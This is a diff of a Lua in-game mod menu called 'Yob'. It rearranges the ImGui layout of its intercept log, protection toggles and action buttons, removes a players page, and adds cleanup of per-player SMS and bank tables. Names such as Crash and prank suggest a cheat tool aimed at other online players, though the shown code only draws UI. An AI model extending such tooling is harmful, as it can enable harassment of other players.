+                local prevX, nextX = px + pw * 0.5 - 64, px + pw * 0.5 + 36
                 ImGui.SetCursorScreenPos(prevX - 10, pagerY - 4)
                 ImGui.InvisibleButton("##pl_prev", 28, 24)
                 if ImGui.IsItemHovered() and ImGui.IsMouseClicked(LEFT, false) then
@@ -5878,17 +5671,16 @@ do
             end
         end
 
-        ------------------------------------------------------------------ 拦截日志
-        local logY = cy + listH + 10
-        dlFill(cx, logY, cx + panelW, logY + logH, PAL.panel, 0.92, 10)
-        dlStroke(cx, logY, cx + panelW, logY + logH, PAL.line, 0.95, 10, 1)
-        dlText(cx + 16, logY + 10, "拦截日志", PAL.ivory, 1.0)
-        dlText(cx + panelW - 96, logY + 10, "最近 " .. tostring(#ProtectLog), PAL.faint, 0.9)
-
+        -- 拦截日志（内嵌在玩家面板底部）
+        local logDivY = py + 236
+        dlLine(px + 16, logDivY, px + pw - 16, logDivY, PAL.line, 0.75, 1)
+        dlText(px + 16, logDivY + 5, "拦截日志", PAL.ivory, 1.0)
+        local logCountTxt = "最近 " .. tostring(#ProtectLog)
+        dlText(px + pw - 16 - textWidth(logCountTxt), logDivY + 5, logCountTxt, PAL.faint, 0.9)
         if #ProtectLog == 0 then
-            dlText(cx + 16, logY + 36, "暂无拦截记录", PAL.muted, 0.9)
+            dlText(px + 16, logDivY + 26, "暂无拦截记录", PAL.muted, 0.9)
         else
-            local ly = logY + 32
+            local ly = logDivY + 23
             local shown = 0
             for i = #ProtectLog, 1, -1 do
                 if shown >= 4 then break end
@@ -5896,42 +5688,28 @@ do
                 local kc = PAL.accentLight
                 if e.kind == "隔离" then kc = PAL.error
                 elseif e.kind == "解除" then kc = PAL.muted end
-                dlText(cx + 16, ly, e.time, PAL.faint, 0.9)
-                dlText(cx + 74, ly, e.kind, kc, 0.95)
-                dlText(cx + 112, ly, shortText(e.text, 105), PAL.muted, 0.95)
+                dlText(px + 16, ly, e.time, PAL.faint, 0.9)
+                dlText(px + 74, ly, e.kind, kc, 0.95)
+                dlText(px + 112, ly, shortText(e.text, 74), PAL.muted, 0.95)
                 ly = ly + 15
                 shown = shown + 1
             end
         end
-    end
 
-    local function drawProtectPage(cx, cy, dt)
-        local col2 = cx + MENU_COL_W + MENU_COL_GAP
-        local cards = {
-            { id = "event",   x = cx,   y = cy },
-            { id = "sync",    x = col2, y = cy },
-            { id = "fx",      x = cx,   y = cy + CARD_H + CARD_GAP },
-            { id = "entity",  x = col2, y = cy + CARD_H + CARD_GAP },
-            { id = "self",    x = cx,   y = cy + 2 * (CARD_H + CARD_GAP) },
-            { id = "collide", x = col2, y = cy + 2 * (CARD_H + CARD_GAP) },
-        }
-        for _, c in ipairs(cards) do
-            drawToggleCard(c.x, c.y, MENU_COL_W, CARD_H, c.id, dt)
+        ------------------------------------------------------------------ 右侧：防护开关与操作
+        local TOGGLE_H, TOGGLE_GAP = 50, 6
+        for i, id in ipairs(FeatureOrder) do
+            drawToggleCard(RIGHT_X, cy + (i - 1) * (TOGGLE_H + TOGGLE_GAP), RIGHT_W, TOGGLE_H, id, dt)
         end
-
-        local statsY = cy + 3 * (CARD_H + CARD_GAP)
-        drawStatsPanel(cx, statsY, MENU_CONTENT_W, dt)
-
-        local actY = statsY + 142 + CARD_GAP
-        drawActionCard(cx, actY, MENU_COL_W, CARD_H, "cleanNow", "立即清理",
-            "执行全部清理与自身校验", actionCleanNow, dt)
-        drawActionCard(col2, actY, MENU_COL_W, CARD_H, "clearStats", "清空统计",
-            "重置所有拦截与清理计数", actionClearStats, dt)
+        local actY = cy + #FeatureOrder * (TOGGLE_H + TOGGLE_GAP) - TOGGLE_GAP + 8
+        local actGap = 8
+        local actW = (RIGHT_W - actGap) / 2
+        drawActionCard(RIGHT_X, actY, actW, 52, "cleanNow", "立即清理", nil, actionCleanNow, dt)
+        drawActionCard(RIGHT_X + actW + actGap, actY, actW, 52, "clearStats", "清空统计", nil, actionClearStats, dt)
     end
 
     Crash.drawOnline = drawOnlinePage
     Crash.drawPrank = drawPrankPage
-    Crash.drawPlayers = drawPlayersPage
     Crash.drawProtect = drawProtectPage
 end
 
@@ -5941,8 +5719,6 @@ local function drawPageContent(pageIdx, cx, cy, dt)
         Crash.drawOnline(cx, cy, dt)
     elseif page and page.id == "prank" then
         Crash.drawPrank(cx, cy, dt)
-    elseif page and page.id == "players" then
-        Crash.drawPlayers(cx, cy, dt)
     else
         Crash.drawProtect(cx, cy, dt)
     end
@@ -5985,8 +5761,6 @@ local function drawNavItem(sbX, sbY, idx, dt)
     elseif item.id == "protect" then
         local r, g, b, a = rgba255(iconCol, 0.95)
         ImGui.AddTriangleFilled(cx - 3.6, cy - 4.4, cx + 4.4, cy, cx - 3.6, cy + 4.4, r, g, b, a)
-    elseif item.id == "players" then
-        dlFill(cx - 4.2, cy - 3, cx + 4.2, cy + 3, iconCol, 0.95, 2)
     else
         dlRing(cx, cy, 3.8, iconCol, 0.95, 1.6)
     end
@@ -6151,7 +5925,6 @@ ClickGUI.AddTab("Yob", renderTab)
 Ui.menuOpen = true
 Ui.menuFocusPending = true
 Ui.lastClock = nil
-log("Yob 已加载 · 版本 " .. YOB_VERSION)
 
 -- 防护循环：特效/实体清理按时间节流执行，无清理项时降频
 Script.RegisterLooped(function()
@@ -6318,6 +6091,12 @@ EventMgr.RegisterHandler(eLuaEvent.ON_UNLOAD, function()
         end
         if type(pr) == "table" and type(pr.smsIdx) == "table" then
             for pid in pairs(pr.smsIdx) do pr.smsIdx[pid] = nil end
+        end
+        if type(pr) == "table" and type(pr.smsZhActive) == "table" then
+            for pid in pairs(pr.smsZhActive) do pr.smsZhActive[pid] = nil end
+        end
+        if type(pr) == "table" and type(pr.smsZhIdx) == "table" then
+            for pid in pairs(pr.smsZhIdx) do pr.smsZhIdx[pid] = nil end
         end
         if type(pr) == "table" and type(pr.bankActive) == "table" then
             for pid in pairs(pr.bankActive) do pr.bankActive[pid] = nil end
